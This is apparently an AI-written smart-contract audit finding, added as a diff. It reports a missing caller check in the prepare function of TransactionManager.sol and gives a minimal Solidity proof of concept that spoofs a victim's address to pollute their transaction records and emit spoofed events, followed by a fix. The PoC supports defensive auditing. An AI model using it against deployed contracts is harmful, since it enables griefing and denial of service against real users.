@@ -1,0 +1,81 @@
+I found **one access-control issue** in `TransactionManager.sol`.
+
+---
+
+### 1) `prepare` — missing sender/user authorization on **sending-chain path**  
+**Location:** `prepare(...)` in `TransactionManager.sol` (sender-side branch, after `if (invariantData.sendingChainId == chainId)`; roughly around the block that checks `amount > 0` and pulls funds from `msg.sender`).
+
+#### Why this is an access control issue
+On the sending-chain flow, the function never enforces:
+
+- `msg.sender == invariantData.user`
+
+So any arbitrary caller can submit a `prepare` where `invariantData.user` is any victim address.
+
+Even though funds are taken from `msg.sender` (or `msg.value`), this still allows unauthorized state writes tied to another user:
+
+- `activeTransactionBlocks[invariantData.user].push(block.number);`
+- `variantTransactionData[digest] = ...` for spoofed user-linked transactions
+- `TransactionPrepared` emitted with spoofed `user`
+
+This is an identity/auth binding flaw: caller is not authorized to act *as* `invariantData.user` on sender-side prepare.
+
+#### Impact
+- Unauthorized pollution of `activeTransactionBlocks[victim]`
+- Potential griefing/DoS amplification, since cleanup uses linear scan (`removeUserActiveBlocks`) and can become expensive as attacker spams entries for victims.
+- Offchain systems may observe spoofed user activity/events.
+
+---
+
+## PoC (minimal)
+
+```solidity
+// Actors:
+// attacker = A
+// victim   = V
+// router   = R
+
+// Assume chainId == sendingChainId for this deployment.
+ITransactionManager.InvariantTransactionData memory inv = ITransactionManager.InvariantTransactionData({
+  user: V,                              // spoofed victim
+  router: R,
+  sendingAssetId: address(0),           // ETH
+  receivingAssetId: address(0),
+  sendingChainFallback: V,
+  receivingAddress: V,
+  callTo: address(0),
+  sendingChainId: CHAIN_ID,             // this chain
+  receivingChainId: CHAIN_ID + 1,
+  callDataHash: keccak256(""),
+  transactionId: keccak256("spam-1")
+});
+
+// attacker calls prepare, not victim
+txManager.prepare{value: 1 wei}(
+  inv,
+  1 wei,
+  block.timestamp + 25 hours,
+  "",
+  "",
+  ""
+);
+
+// Succeeds despite A != V
+// And victim-scoped state is modified:
+uint256[] memory blocks = txManager.getActiveTransactionBlocks(V);
+assert(blocks.length > 0);
+```
+
+---
+
+### Recommended fix
+In `prepare`, sender-side branch should require caller authorization, e.g.:
+
+```solidity
+if (invariantData.sendingChainId == chainId) {
+    require(msg.sender == invariantData.user, "prepare: USER_MISMATCH");
+    ...
+}
+```
+
+(Or explicitly document and redesign if delegated submission is intended, with signature-based authorization from `invariantData.user`.)
